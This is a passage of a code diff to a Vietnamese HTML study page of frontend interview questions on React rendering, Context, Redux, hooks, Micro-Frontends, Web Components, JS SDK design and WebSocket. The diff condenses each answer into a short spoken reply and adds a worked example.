-          <div class="qa-tip"><b>Kinh nghiệm phỏng vấn:</b> Luôn nhắc <b>đo trước bằng React DevTools Profiler</b> (bật <i>Highlight updates</i>) rồi mới memoize — lạm dụng <code>useMemo</code>/<code>React.memo</code> khắp nơi tốn thêm RAM và chi phí so sánh props.</div>
+          <div class="qa-core"><b>Trả lời phỏng vấn (30s):</b> "Component re-render khi: (1) <b>State nội bộ đổi</b>, (2) <b>Component cha re-render</b> (kéo mọi con re-render theo dù props không đổi!), hoặc (3) <b>Context value đổi</b>. Để tối ưu, mình ưu tiên sửa kiến trúc trước (<b>đẩy state xuống con, dùng <code>props.children</code></b>), sau đó mới đo bằng React Profiler để bọc <code>React.memo</code>, <code>useMemo</code>, <code>useCallback</code> ở đúng điểm nóng."</div>
+          <details class="qa-ex-details">
+            <summary><i data-lucide="lightbulb" class="i"></i><span>Ví dụ thực tế (Bấm để mở rộng)</span><i data-lucide="chevron-down" class="qa-ex-chev"></i></summary>
+            <div class="qa-ex-body">
+              <div class="qa-ex-box">
+                <div class="qa-ex-box-title">Tình huống: Mở/đóng Tooltip ở Header làm cả Bảng dữ liệu 500 dòng bên dưới giật lag</div>
+                <p>State <code>isTooltipOpen</code> đặt ở component cha <code>Layout</code>. Đẩy <code>isTooltipOpen</code> vào riêng <code>&lt;HeaderTooltip /&gt;</code> (hoặc truyền bảng qua <code>children</code>) → khi mở Tooltip, 500 dòng bảng đứng yên 0 lần re-render mà không cần <code>React.memo</code>!</p>
+              </div>
+              <div class="qa-ex-takeaway"><b>Ghi nhớ:</b> Cô lập State trước, <code>React.memo</code> + <code>useCallback</code> sau khi đã đo bằng React DevTools Profiler.</div>
+            </div>
+          </details>
         </div>
       </details>
 
+      <!-- Q08 -->
       <details class="qa-item">
         <summary><span class="qa-no">Q08</span><span class="qa-q">useContext khi cập nhật có gây re-render không? Cách xử lý tối ưu?</span><span class="qa-tags"><span class="chip">Context API</span><span class="chip">Performance</span></span><i data-lucide="chevron-down" class="qa-chev"></i></summary>
         <div class="qa-ans">
-          <p><b>Trả lời thẳng: CÓ.</b> Khi <code>value</code> của <code>Provider</code> thay đổi tham chiếu (theo <code>Object.is</code>), <b>tất cả component nào gọi <code>useContext(MyContext)</code> sẽ bắt buộc re-render</b> — kể cả component con đó đã bọc <code>React.memo</code> và kể cả nó chỉ dùng 1 field không hề thay đổi trong object <code>value</code>.</p>
-          <p><b>4 cách tối ưu chuẩn Senior:</b></p>
-          <ol>
-            <li><b>Memoize object <code>value</code>:</b> Bọc <code>const value = useMemo(() =&gt; ({ user, theme }), [user, theme])</code> để cha re-render không vô tình tạo object mới.</li>
-            <li><b>Tách Context theo tần suất thay đổi (Split Context):</b> Tách riêng <code>StateContext</code> và <code>DispatchContext</code> (vì <code>dispatch</code> ổn định, component chỉ cần gọi action sẽ không bao giờ re-render khi state đổi).</li>
-            <li><b>Dùng Context cho dữ liệu ít đổi:</b> Theme, Locale, Auth User.</li>
-            <li><b>Dùng external store có selector cho state đổi liên tục:</b> <b>Zustand</b>, <b>Redux Toolkit</b> (<code>useSelector</code>) hoặc <code>useSyncExternalStore</code> — chỉ re-render đúng component có slice dữ liệu thay đổi.</li>
-          </ol>
+          <div class="qa-core"><b>Trả lời phỏng vấn (30s):</b> "<b>CÓ.</b> Khi <code>value</code> của Context Provider đổi reference, <b>tất cả component gọi <code>useContext</code> đều bị ép re-render</b> (dù đã bọc <code>React.memo</code> hay chỉ dùng 1 field không đổi). Cách tối ưu là: memoize object <code>value</code> bằng <code>useMemo</code>, tách nhỏ <code>StateContext</code> vs <code>DispatchContext</code>, hoặc chuyển sang <b>Zustand / Redux Selector</b> cho dữ liệu đổi liên tục."</div>
+          <details class="qa-ex-details">
+            <summary><i data-lucide="lightbulb" class="i"></i><span>Ví dụ thực tế (Bấm để mở rộng)</span><i data-lucide="chevron-down" class="qa-ex-chev"></i></summary>
+            <div class="qa-ex-body">
+              <div class="qa-ex-box">
+                <div class="qa-ex-box-title">Tình huống: Nhét cả <code>theme</code>, <code>user</code> và <code>notificationsCount</code> vào chung 1 AppContext</div>
+                <p>Mỗi 5 giây có 1 thông báo mới làm <code>notificationsCount</code> tăng → toàn bộ nút bấm, menu, footer chỉ đọc <code>theme</code> cũng bị re-render theo! Tách <code>NotificationContext</code> riêng hoặc dùng Zustand selector <code>useStore(s =&gt; s.theme)</code> là hết ngay.</p>
+              </div>
+              <div class="qa-ex-takeaway"><b>Ghi nhớ:</b> Context hợp cho dữ liệu toàn cục ít đổi (Theme, Auth, Locale); đổi liên tục hãy dùng Store có Selector.</div>
+            </div>
+          </details>
         </div>
       </details>
 
+      <!-- Q09 -->
       <details class="qa-item">
         <summary><span class="qa-no">Q09</span><span class="qa-q">Redux có lưu persist data không?</span><span class="qa-tags"><span class="chip">Redux</span><span class="chip">State</span></span><i data-lucide="chevron-down" class="qa-chev"></i></summary>
         <div class="qa-ans">
-          <p><b>KHÔNG.</b> Redux là một <b>kiến trúc quản lý state (State Management Pattern)</b> theo luồng dữ liệu một chiều (Unidirectional Data Flow: <code>UI → dispatch(Action) → Reducer → Store</code>). Toàn bộ state của Redux chỉ tồn tại <b>in-memory (trên RAM)</b> — khi người dùng F5 / reload trang, state sẽ reset về <code>initialState</code>.</p>
-          <p><b>Muốn persist dữ liệu khi reload thì làm sao?</b></p>
-          <ul>
-            <li>Kết hợp thư viện <b><code>redux-persist</code></b> (hoặc middleware tự viết) để đồng bộ một phần store (<i>whitelist</i>) xuống <code>localStorage</code>, <code>sessionStorage</code> hoặc <code>IndexedDB</code>, và <b>rehydrate</b> lại khi app khởi chạy.</li>
-            <li><b>Best practice:</b> Chỉ persist state thực sự cần (cart, user preferences), <b>không persist token nhạy cảm</b> vào <code>localStorage</code> và không persist server-cache (dùng React Query / RTK Query).</li>
-          </ul>
+          <div class="qa-core"><b>Trả lời phỏng vấn (30s):</b> "<b>KHÔNG.</b> Redux chỉ quản lý state <b>trên RAM (in-memory)</b> theo luồng một chiều, nên khi người dùng bấm F5/reload trang là toàn bộ state sẽ reset về ban đầu. Muốn giữ lại dữ liệu sau khi F5 thì phải kết hợp <code>redux-persist</code> (hoặc tự lưu xuống <code>localStorage/IndexedDB</code>) nhưng chỉ nên lưu UI state/giỏ hàng, tuyệt đối không lưu token nhạy cảm."</div>
+          <details class="qa-ex-details">
+            <summary><i data-lucide="lightbulb" class="i"></i><span>Ví dụ thực tế (Bấm để mở rộng)</span><i data-lucide="chevron-down" class="qa-ex-chev"></i></summary>
+            <div class="qa-ex-body">
+              <div class="qa-ex-box">
+                <div class="qa-ex-box-title">Tình huống: Khách chọn 5 món vào Giỏ hàng rồi lỡ tay bấm F5 trình duyệt</div>
+                <p>Dùng <code>redux-persist</code> whitelist riêng slice <code>cart</code> xuống <code>localStorage</code> → F5 xong giỏ hàng vẫn còn nguyên, trong khi các slice loading/error tạm thời tự reset sạch sẽ!</p>
+              </div>
+              <div class="qa-ex-takeaway"><b>Ghi nhớ:</b> Redux = State trên RAM; muốn sống sót qua F5 cần đồng bộ xuống Storage (<code>localStorage / IndexedDB</code>).</div>
+            </div>
+          </details>
         </div>
       </details>
 
+      <!-- Q09.1 -->
       <details class="qa-item">
         <summary><span class="qa-no">Q09.1</span><span class="qa-q">Props vs State? Pass Props tránh Prop Drilling &amp; Controlled vs Uncontrolled Form?</span><span class="qa-tags"><span class="chip">Props / State</span><span class="chip">Câu hỏi thực chiến</span></span><i data-lucide="chevron-down" class="qa-chev"></i></summary>
         <div class="qa-ans">
-          <ul>
-            <li><b>Props vs State:</b> <code>Props</code> là dữ liệu truyền từ cha xuống con (<b>read-only / immutable</b>). <code>State</code> là dữ liệu nội bộ do component tự quản lý và thay đổi theo tương tác người dùng.</li>
-            <li><b>Pass Props &amp; tránh Prop Drilling (truyền qua 4–5 tầng trung gian):</b> (1) <b>Component Composition (<code>children</code> / slots)</b> — ưu tiên số 1, không cần thư viện; (2) <b>React Context API</b> cho dữ liệu toàn cục ít đổi (theme, auth); (3) <b>State Management</b> (Zustand / Redux Toolkit) cho shared state phức tạp.</li>
-            <li><b>Controlled vs Uncontrolled Form:</b> <i>Controlled</i> lưu giá trị input trong React state (<code>value</code> + <code>onChange</code> — dễ validate tức thì nhưng re-render mỗi phím gõ). <i>Uncontrolled</i> để DOM tự giữ giá trị và đọc qua <code>useRef</code> (nhanh, ít re-render — đó là lý do <b>React Hook Form</b> cực nhanh).</li>
-          </ul>
+          <div class="qa-core"><b>Trả lời phỏng vấn (30s):</b> "<b>Props</b> là dữ liệu truyền từ cha xuống con (chỉ đọc), còn <b>State</b> là dữ liệu nội bộ tự quản lý của component. Để tránh truyền Props qua 4–5 tầng (Prop Drilling), mình ưu tiên dùng <b>Component Composition (<code>children</code>)</b> trước, rồi mới tới Context hoặc Zustand. Với Form nhiều ô nhập, mình chọn <b>Uncontrolled (React Hook Form)</b> để không re-render mỗi phím gõ."</div>
+          <details class="qa-ex-details">
+            <summary><i data-lucide="lightbulb" class="i"></i><span>Ví dụ thực tế (Bấm để mở rộng)</span><i data-lucide="chevron-down" class="qa-ex-chev"></i></summary>
+            <div class="qa-ex-body">
+              <div class="qa-ex-box">
+                <div class="qa-ex-box-title">Tình huống: Form đăng ký hồ sơ 40 trường nhập liệu bị giật khi gõ</div>
+                <p>Nếu dùng Controlled Input (<code>useState</code> cho cả form), gõ 1 chữ cái là cả 40 ô input re-render! Chuyển sang <b>React Hook Form (Uncontrolled + ref)</b> → 0 lần re-render khi gõ, chỉ validate mượt lúc blur/submit!</p>
+              </div>
+              <div class="qa-ex-takeaway"><b>Ghi nhớ:</b> Form nhỏ cần phản hồi từng phím → Controlled; Form lớn 10–50 field → Uncontrolled (React Hook Form).</div>
+            </div>
+          </details>
         </div>
       </details>
 
+      <!-- Q09.2 -->
       <details class="qa-item">
         <summary><span class="qa-no">Q09.2</span><span class="qa-q">Các React Hooks phổ biến &amp; so sánh useEffect(() =&gt; {}, []) vs [value]?</span><span class="qa-tags"><span class="chip">Hooks</span><span class="chip">useEffect</span></span><i data-lucide="chevron-down" class="qa-chev"></i></summary>
         <div class="qa-ans">
-          <ul>
-            <li><b>Hooks cốt lõi:</b> <code>useState</code> / <code>useReducer</code> (state), <code>useEffect</code> / <code>useLayoutEffect</code> (side-effects), <code>useRef</code> (tham chiếu DOM hoặc giữ biến mutable không gây re-render), <code>useMemo</code> / <code>useCallback</code> (memoize), <code>useContext</code>, <code>useTransition</code> / <code>useDeferredValue</code> (React 18+ ưu tiên UI mượt).</li>
-            <li><b>3 dạng <code>useEffect</code>:</b>
+          <div class="qa-core"><b>Trả lời phỏng vấn (30s):</b> "Ngoài các hook cơ bản (<code>useState, useRef, useMemo, useCallback, useContext</code>), với <code>useEffect</code> cần phân biệt rõ 3 kiểu: mảng rỗng <code>[]</code> chỉ chạy <b>1 lần sau mount</b> (và cleanup lúc unmount); có dependency <code>[value]</code> sẽ <b>chạy lại cleanup cũ rồi chạy effect mới mỗi khi <code>value</code> đổi</b>; còn không truyền mảng deps thì chạy sau mọi lần render (rất dễ lặp vô hạn)."</div>
+          <details class="qa-ex-details">
+            <summary><i data-lucide="lightbulb" class="i"></i><span>Ví dụ thực tế (Bấm để mở rộng)</span><i data-lucide="chevron-down" class="qa-ex-chev"></i></summary>
+            <div class="qa-ex-body">
+              <div class="qa-ex-box">
+                <div class="qa-ex-box-title">Tình huống: Gõ tìm kiếm nhanh gây lỗi dữ liệu cũ đè dữ liệu mới (Race Condition) trong <code>useEffect([query])</code></div>
+                <p>User gõ "a" (API trả chậm 800ms), rồi gõ tiếp "ab" (API trả nhanh 100ms). Nếu không cleanup, kết quả của "a" về sau lại ghi đè lên màn hình của "ab"!</p>
+              </div>
               <ul>
-                <li><code>useEffect(fn, [])</code>: Chạy <b>1 lần duy nhất</b> sau khi mount; hàm return cleanup chạy khi unmount (gọi API khởi tạo, gắn listener).</li>
-                <li><code>useEffect(fn, [id])</code>: Chạy sau mount và chạy lại mỗi khi <code>id</code> đổi (luôn chạy <b>cleanup của lần trước</b> trước khi chạy effect mới → tránh race condition bằng <code>AbortController</code>!).</li>
-                <li><code>useEffect(fn)</code> (không có deps): Chạy sau <b>mọi lần render</b> — hiếm dùng, dễ gây vòng lặp vô hạn nếu có <code>setState</code> bên trong.</li>
+                <li><b>Cách fix chuẩn:</b> Tạo <code>const controller = new AbortController()</code> trong <code>useEffect</code>, truyền <code>signal: controller.signal</code> vào <code>fetch</code>, và <code>return () =&gt; controller.abort()</code> trong cleanup!</li>
               </ul>
-            </li>
-          </ul>
+              <div class="qa-ex-takeaway"><b>Mẹo PV:</b> Nhắc tới <b><code>AbortController</code></b> trong cleanup của <code>useEffect([id])</code> là điểm cộng rất lớn.</div>
+            </div>
+          </details>
         </div>
       </details>
 
+      <!-- Q09.3 -->
       <details class="qa-item">
         <summary><span class="qa-no">Q09.3</span><span class="qa-q">Redux 3 nguyên lý, Thunk vs Saga, connect() vs Hooks &amp; Khi nào dùng Context vs Redux?</span><span class="qa-tags"><span class="chip">Redux</span><span class="chip">Context vs Redux</span></span><i data-lucide="chevron-down" class="qa-chev"></i></summary>
         <div class="qa-ans">
-          <ul>
-            <li><b>3 nguyên lý của Redux:</b> (1) <b>Single Source of Truth</b> (1 Store duy nhất), (2) <b>State is Read-Only</b> (chỉ đổi qua <code>dispatch(action)</code>), (3) <b>Changes made with Pure Functions</b> (Reducer thuần túy trả về state mới — Redux Toolkit dùng Immer giúp viết cú pháp mutate an toàn).</li>
-            <li><b>Redux Thunk vs Redux Saga:</b> <b>Thunk</b> dùng hàm async đơn giản (đủ cho 90% dự án, tích hợp sẵn trong Redux Toolkit <code>createAsyncThunk</code>). <b>Saga</b> dùng ES6 Generator (<code>yield</code>) — mạnh cho luồng bất đồng bộ siêu phức tạp (hủy request cũ <code>takeLatest</code>, debounce, polling, race).</li>
-            <li><b><code>connect()</code> vs <code>useSelector/useDispatch</code>:</b> <code>connect()</code> là HOC đời cũ nhiều boilerplate; hiện đại luôn dùng Hooks (<code>useSelector</code> + <code>useDispatch</code>) gọn và dễ gõ TypeScript hơn.</li>
-            <li><b>Khi nào chọn Context vs Redux vs React Query?</b>
-              <ul>
-                <li><b>Server State (dữ liệu từ API):</b> Dùng <b>TanStack Query / RTK Query</b> (tự lo caching, refetch, loading/error) — đừng nhét hết API vào Redux!</li>
-                <li><b>UI Global ít đổi (Theme, Auth, Locale):</b> Dùng <b>React Context</b>.</li>
-                <li><b>Client State phức tạp đổi liên tục (Editor, Cart lớn, Multi-step workflow):</b> Dùng <b>Redux Toolkit</b> hoặc <b>Zustand</b>.</li>
-              </ul>
-            </li>
-          </ul>
+          <div class="qa-core"><b>Trả lời phỏng vấn (30s):</b> "Redux dựa trên 3 nguyên lý: <b>1 Store duy nhất</b>, <b>State chỉ đọc</b> (đổi qua <code>dispatch</code>), và <b>Reducer là Pure Function</b>. Hiện đại mình dùng Redux Toolkit với Hooks (<code>useSelector/useDispatch</code>) và <code>createAsyncThunk</code> thay cho <code>connect()</code> cũ hay Saga nặng nề. Đặc biệt: dữ liệu API mình dùng <b>TanStack Query</b>, theme/auth dùng <b>Context</b>, chỉ state client phức tạp mới dùng Redux/Zustand."</div>
+          <details class="qa-ex-details">
+            <summary><i data-lucide="lightbulb" class="i"></i><span>Ví dụ thực tế (Bấm để mở rộng)</span><i data-lucide="chevron-down" class="qa-ex-chev"></i></summary>
+            <div class="qa-ex-body">
+              <div class="qa-ex-box">
+                <div class="qa-ex-box-title">Tình huống: Dự án cũ viết hàng trăm dòng Redux Action/Reducer chỉ để lưu Loading &amp; List sản phẩm từ API</div>
+                <p>Chuyển phần gọi API sang <b>TanStack Query (React Query)</b> → xóa bỏ được 70% code boilerplate Redux mà lại có sẵn cache, tự động retry, refetch khi focus tab và deduplicate request!</p>
+              </div>
+              <div class="qa-ex-takeaway"><b>Câu chốt PV:</b> "Tách bạch <b>Server State</b> (React Query/RTK Query) khỏi <b>Client UI State</b> (Context/Zustand/Redux)."</div>
+            </div>
+          </details>
         </div>
       </details>
+
     </div>
   </section>
 
@@ -341,59 +357,72 @@ console.log('4');
     </div>
 
     <div class="qa-list">
+
+      <!-- Q10 -->
       <details class="qa-item">
         <summary><span class="qa-no">Q10</span><span class="qa-q">Micro-Frontend là gì? Dùng ở chỗ nào / dự án nào và khi nào KHÔNG nên dùng?</span><span class="qa-tags"><span class="chip">Architecture</span><span class="chip">MFE</span></span><i data-lucide="chevron-down" class="qa-chev"></i></summary>
         <div class="qa-ans">
-          <p><b>Micro-Frontend (MFE)</b> là kiến trúc chia một ứng dụng Frontend lớn thành nhiều ứng dụng nhỏ độc lập theo <b>Business Domain</b> (VD: Checkout, Product, Analytics). Mỗi team có thể phát triển, test và <b>deploy độc lập</b> (thậm chí khác framework).</p>
-          <p><b>Các kỹ thuật triển khai phổ biến:</b></p>
-          <ul>
-            <li><b>Webpack / Vite Module Federation:</b> Chia sẻ module &amp; thư viện chung (React, Design System) lúc runtime — tối ưu UX nhất.</li>
-            <li><b>Single-SPA / qiankun:</b> App Shell điều phối mount/unmount các sub-app theo URL route.</li>
-            <li><b>Web Components / iframe:</b> Cô lập CSS/JS mạnh cho widget nhúng độc lập.</li>
-          </ul>
-          <p><b>Dùng ở dự án nào?</b> Tổ chức lớn có <b>nhiều squad/team</b> làm trên cùng 1 super-app/portal (VD: sàn TMĐT, ngân hàng số, nền tảng SaaS nhiều module), hoặc cần <b>migrate dần legacy app</b> (AngularJS/Vue 2 → React) mà không rewrite toàn bộ.</p>
-          <div class="qa-avoid"><b>Khi nào KHÔNG nên dùng:</b> Team nhỏ (&lt; 10–15 FE) hoặc sản phẩm chưa đủ phức tạp. MFE tăng mạnh chi phí vận hành (CI/CD phức tạp, trùng lặp bundle nếu lệch version thư viện, khó chia sẻ state &amp; Design System nhất quán). Lúc đó <b>Modular Monolith / Monorepo (Turborepo/Nx)</b> tốt hơn nhiều.</div>
+          <div class="qa-core"><b>Trả lời phỏng vấn (30s):</b> "<b>Micro-Frontend</b> chia 1 web app khổng lồ thành nhiều app nhỏ theo nghiệp vụ để nhiều team phát triển và <b>deploy độc lập</b> (dùng Module Federation hoặc Single-SPA). Nó rất hợp cho siêu ứng dụng/portal doanh nghiệp có nhiều squad hoặc khi migrate dần app cũ. Ngược lại, nếu team dưới 10–15 FE thì <b>không nên dùng</b> vì chi phí CI/CD và đồng bộ thư viện rất tốn kém."</div>
+          <details class="qa-ex-details">
+            <summary><i data-lucide="lightbulb" class="i"></i><span>Ví dụ thực tế (Bấm để mở rộng)</span><i data-lucide="chevron-down" class="qa-ex-chev"></i></summary>
+            <div class="qa-ex-body">
+              <div class="qa-ex-box">
+                <div class="qa-ex-box-title">Tình huống: Nền tảng doanh nghiệp tích hợp nhiều công cụ nội bộ (như OPSWAT Connect)</div>
+                <p>Team Legal Entities, Team HR và Team Wallboard phát triển các module riêng, build bằng Module Federation và ghép chung vào 1 Shell Menu + Keycloak SSO duy nhất — team nào có bug chỉ cần deploy lại đúng micro-app của team đó trong 2 phút!</p>
+              </div>
+              <div class="qa-ex-takeaway"><b>Ghi nhớ:</b> Team nhỏ → Monorepo (Nx/Turborepo). Nhiều squad độc lập → Micro-Frontend.</div>
+            </div>
+          </details>
         </div>
       </details>
 
+      <!-- Q11 -->
       <details class="qa-item">
         <summary><span class="qa-no">Q11</span><span class="qa-q">Web Component là gì? Khác nhau giữa Web Component và iframe?</span><span class="qa-tags"><span class="chip">Web Standards</span><span class="chip">Shadow DOM</span></span><i data-lucide="chevron-down" class="qa-chev"></i></summary>
         <div class="qa-ans">
-          <p><b>Web Component</b> là bộ tiêu chuẩn gốc của trình duyệt (framework-agnostic) cho phép tạo thẻ HTML tùy biến có khả năng đóng gói, gồm 3 công nghệ chính: <b>Custom Elements</b> (<code>customElements.define</code>), <b>Shadow DOM</b> (cô lập CSS/DOM) và <b>HTML Templates</b> (<code>&lt;template&gt;</code>, <code>&lt;slot&gt;</code>).</p>
+          <div class="qa-core"><b>Trả lời phỏng vấn (30s):</b> "<b>Web Component</b> là chuẩn gốc trình duyệt (Custom Elements + <b>Shadow DOM</b>) giúp tạo thẻ HTML đóng gói CSS/DOM và dùng chung được ở mọi framework. Khác biệt lớn nhất với <b><code>&lt;iframe&gt;</code></b> là: Web Component dùng chung JS runtime với trang chủ (nhẹ, resize mượt, SEO tốt) còn <code>iframe</code> cô lập hoàn toàn cả Origin lẫn JS context (an toàn bảo mật tuyệt đối cho thanh toán)."</div>
           <div class="sd-table-wrap">
             <table class="sd-table">
               <thead><tr><th>Tiêu chí</th><th>Web Component (Shadow DOM)</th><th>&lt;iframe&gt;</th></tr></thead>
               <tbody>
-                <tr><td><b>Mức độ cô lập</b></td><td>Cô lập <b>CSS &amp; DOM tree</b>, nhưng <b>dùng chung JS runtime &amp; Origin</b> với trang host.</td><td>Cô lập <b>hoàn toàn</b> (Origin riêng, JS context riêng, CSS riêng, Storage riêng).</td></tr>
-                <tr><td><b>Bảo mật</b></td><td>Thấp hơn — code JS có thể đọc <code>window</code>, Cookie của trang chủ (nếu cùng origin).</td><td>Cao (hỗ trợ thuộc tính <code>sandbox</code>) — an toàn cho thanh toán/quảng cáo bên thứ 3.</td></tr>
-                <tr><td><b>Hiệu năng &amp; RAM</b></td><td>Nhẹ, chạy ngay trong cùng document, khởi tạo nhanh, resize tự nhiên theo nội dung.</td><td>Nặng hơn (tạo browsing context/process riêng), phải sync chiều cao thủ công qua <code>postMessage</code>.</td></tr>
-                <tr><td><b>Giao tiếp &amp; SEO</b></td><td>Gọi trực tiếp props/CustomEvent rất mượt; hỗ trợ SEO tốt hơn.</td><td>Phải dùng <code>window.postMessage</code>; tách biệt SEO với trang chủ.</td></tr>
+                <tr><td><b>Cô lập</b></td><td>Cô lập CSS &amp; DOM, <b>chung JS &amp; Origin</b></td><td>Cô lập hoàn toàn (Origin riêng, JS riêng)</td></tr>
+                <tr><td><b>Bảo mật</b></td><td>Thấp hơn (JS cùng origin đọc được nhau)</td><td>Cao (có <code>sandbox</code>)</td></tr>
+                <tr><td><b>Chọn khi nào</b></td><td>Design System đa framework, Widget nhẹ</td><td>Cổng thanh toán, nhúng nội dung 3rd-party lạ</td></tr>
               </tbody>
             </table>
           </div>
-          <div class="qa-tip"><b>Khi nào chọn cái nào?</b> Dùng <b>Web Component</b> cho Design System đa framework, widget nhẹ cần hòa hợp layout (chat bubble, popup, form nhúng). Dùng <b>iframe</b> khi cần cách ly bảo mật tuyệt đối (Payment form PCI-DSS, nội dung untrusted 3rd-party).</div>
+          <details class="qa-ex-details">
+            <summary><i data-lucide="lightbulb" class="i"></i><span>Ví dụ thực tế (Bấm để mở rộng)</span><i data-lucide="chevron-down" class="qa-ex-chev"></i></summary>
+            <div class="qa-ex-body">
+              <div class="qa-ex-box">
+                <div class="qa-ex-box-title">Tình huống: Xây bong bóng Chat hỗ trợ khách hàng (Web Component) vs Form nhập thẻ Visa (iframe)</div>
+                <p>1. <b>Chat Widget</b> nhúng vào web khách hàng: dùng <b>Web Component + Shadow DOM</b> để CSS nút bấm của khách hàng không làm vỡ giao diện chat mà vẫn mở popup mượt.<br>
+                2. <b>Form nhập số thẻ ngân hàng:</b> Bắt buộc dùng <b><code>&lt;iframe&gt;</code></b> từ Stripe/VNPay để JS trên trang web chủ không thể đọc trộm số thẻ của khách!</p>
+              </div>
+              <div class="qa-ex-takeaway"><b>Câu chốt PV:</b> "Cần giao diện hòa hợp + nhẹ → Web Component; cần cách ly bảo mật tuyệt đối → iframe."</div>
+            </div>
+          </details>
         </div>
       </details>
 
+      <!-- Q12 -->
       <details class="qa-item">
         <summary><span class="qa-no">Q12</span><span class="qa-q">Làm sao để thiết kế và đo lường một JS SDK tối ưu?</span><span class="qa-tags"><span class="chip">JS SDK</span><span class="chip">Performance</span></span><i data-lucide="chevron-down" class="qa-chev"></i></summary>
         <div class="qa-ans">
-          <p>Khi xây JS SDK nhúng vào website khách hàng (như Tracking/Analytics, Chat Widget, CDP SDK), nguyên tắc tối thượng là: <b>"Không bao giờ được làm chậm hoặc làm hỏng website của khách hàng"</b>.</p>
-          <p><b>1. Thiết kế kỹ thuật tối ưu:</b></p>
-          <ul>
-            <li><b>Async Loader + Command Queue (Stub pattern):</b> Đoạn snippet nhúng tải bất đồng bộ (<code>async</code>), tạo sẵn hàng đợi (giống <code>gtag</code>/<code>fbq</code>) để khách hàng gọi API trước khi file SDK tải xong.</li>
-            <li><b>Bundle siêu nhẹ:</b> Viết bằng Vanilla TS/Preact, <b>zero external dependencies</b>, tree-shaking, minify + Brotli/Gzip (mục tiêu core loader &lt; 10–25 KB gzipped) và lazy-load module phụ.</li>
-            <li><b>Cô lập hoàn toàn:</b> Không làm ô nhiễm <code>window</code> (chỉ expose 1 namespace duy nhất), bọc UI trong <b>Shadow DOM</b> để tránh xung đột CSS, bọc <code>try/catch</code> toàn bộ entry point để lỗi SDK không crash app host.</li>
-            <li><b>Tối ưu Network:</b> Gom batch events, dùng <code>navigator.sendBeacon()</code> khi user đóng tab (<code>visibilitychange</code>) để không mất dữ liệu và không chặn điều hướng.</li>
-          </ul>
-          <p><b>2. Cách ĐO LƯỜNG (Metrics định lượng):</b></p>
-          <ul>
-            <li><b>Bundle Size Budget:</b> Kiểm tra tự động trong CI bằng <code>size-limit</code> / Bundlephobia (raw &amp; gzip/brotli).</li>
-            <li><b>Impact lên Web Vitals của trang Host:</b> So sánh <b>Before vs After</b> nhúng SDK bằng Lighthouse / WebPageTest — đo <b>TBT (Total Blocking Time)</b>, <b>Long Tasks (&gt; 50ms)</b> trên Main Thread, <b>INP</b> và <b>CLS = 0</b>.</li>
-            <li><b>Runtime Telemetry:</b> Dùng <code>PerformanceObserver</code> / <code>performance.mark()</code> đo thời gian init SDK (mục tiêu &lt; 10–20ms), tỷ lệ lỗi (Error rate &lt; 0.01%) và Memory footprint qua heap profiling.</li>
-          </ul>
+          <div class="qa-core"><b>Trả lời phỏng vấn (30s):</b> "Nguyên tắc số 1 của JS SDK nhúng sang web khách hàng là <b>không bao giờ làm chậm hay crash web của họ</b>. Về thiết kế: mình dùng <b>Async Loader + Stub Queue</b>, viết Vanilla TS không phụ thuộc thư viện ngoài (bundle &lt; 15KB gzip), bọc <code>try/catch</code> mọi entry point, dùng Shadow DOM nếu có UI và gửi tracking lúc đóng tab bằng <code>navigator.sendBeacon()</code>. Về đo lường: so sánh <b>TBT, Long Tasks, CLS</b> trước/sau khi nhúng."</div>
+          <details class="qa-ex-details">
+            <summary><i data-lucide="lightbulb" class="i"></i><span>Ví dụ thực tế (Bấm để mở rộng)</span><i data-lucide="chevron-down" class="qa-ex-chev"></i></summary>
+            <div class="qa-ex-body">
+              <div class="qa-ex-box">
+                <div class="qa-ex-box-title">Tình huống: Khách hàng phàn nàn gắn SDK Tracking vào làm nút Mua hàng bấm không ăn trên Mobile</div>
+                <p>Kiểm tra Lighthouse thấy SDK cũ nặng 180KB (nhúng nguyên thư viện lodash + moment) và gọi <code>fetch</code> đồng bộ lúc <code>beforeunload</code>. Cắt bỏ thư viện ngoài còn <b>9KB gzip</b>, gom batch event 5 giây gửi 1 lần bằng <code>sendBeacon</code> → Long Task biến mất, TBT về 0ms!</p>
+              </div>
+              <div class="qa-ex-takeaway"><b>Ghi nhớ:</b> Đo SDK bằng <b><code>size-limit</code></b> (dung lượng) và tác động lên <b>TBT / INP / CLS</b> của trang host.</div>
+            </div>
+          </details>
         </div>
       </details>
+
     </div>
   </section>
 
@@ -405,17 +434,12 @@ console.log('4');
     </div>
 
     <div class="qa-list">
+
+      <!-- Q13 -->
       <details class="qa-item">
         <summary><span class="qa-no">Q13</span><span class="qa-q">WebSocket và HTTP khác nhau gì? Giao thức tầng dưới, cơ chế hoạt động &amp; cách implement?</span><span class="qa-tags"><span class="chip">WebSocket</span><span class="chip">TCP/HTTP</span></span><i data-lucide="chevron-down" class="qa-chev"></i></summary>
         <div class="qa-ans">
-          <p><b>1. Giao thức tầng dưới:</b> Cả HTTP/1.1, HTTP/2 và WebSocket đều chạy trên tầng vận chuyển <b>TCP</b> (và TLS nếu là HTTPS / WSS; riêng HTTP/3 chạy trên QUIC/UDP). WebSocket <b>mượn HTTP để bắt tay (Handshake)</b> rồi nâng cấp kết nối TCP đó thành kênh hai chiều liên tục.</p>
-          <p><b>2. Cơ chế hoạt động (Lifecycle):</b></p>
-          <ol>
-            <li>Client gửi HTTP GET request kèm header <code>Upgrade: websocket</code>, <code>Connection: Upgrade</code>, <code>Sec-WebSocket-Key</code>.</li>
-            <li>Server đồng ý và trả về <b><code>101 Switching Protocols</code></b>.</li>
-            <li>Từ lúc này kết nối TCP được giữ mở <b>Full-Duplex</b> (2 chiều đồng thời): cả Client và Server đều có thể chủ động đẩy <b>data frames</b> (nhẹ chỉ 2–14 bytes overhead, không kèm HTTP headers cồng kềnh).</li>
-          </ol>
-
+          <div class="qa-core"><b>Trả lời phỏng vấn (30s):</b> "Cả HTTP và WebSocket đều chạy trên nền <b>TCP</b> (hoặc TLS với WSS). Điểm khác biệt là HTTP giao tiếp 1 chiều hỏi-đáp rồi đóng, còn WebSocket mượn HTTP bắt tay (<code>101 Switching Protocols</code>) rồi giữ mở một <b>đường ống TCP 2 chiều liên tục (Full-Duplex)</b> để Server chủ động đẩy tin xuống tức thì với overhead siêu nhẹ. Ở Production cần tự viết thêm <b>Ping/Pong Heartbeat</b> và <b>Auto-Reconnect</b>."</div>
           <figure class="sd-figure">
             <svg class="sd-diagram" viewBox="0 0 760 235" role="img" aria-label="So sánh luồng giao tiếp HTTP Request-Response và WebSocket Full-Duplex">
               <defs>
@@ -426,7 +450,6 @@ console.log('4');
                   <path d="M 0 1 L 10 5 L 0 9 z" fill="var(--ok)"/>
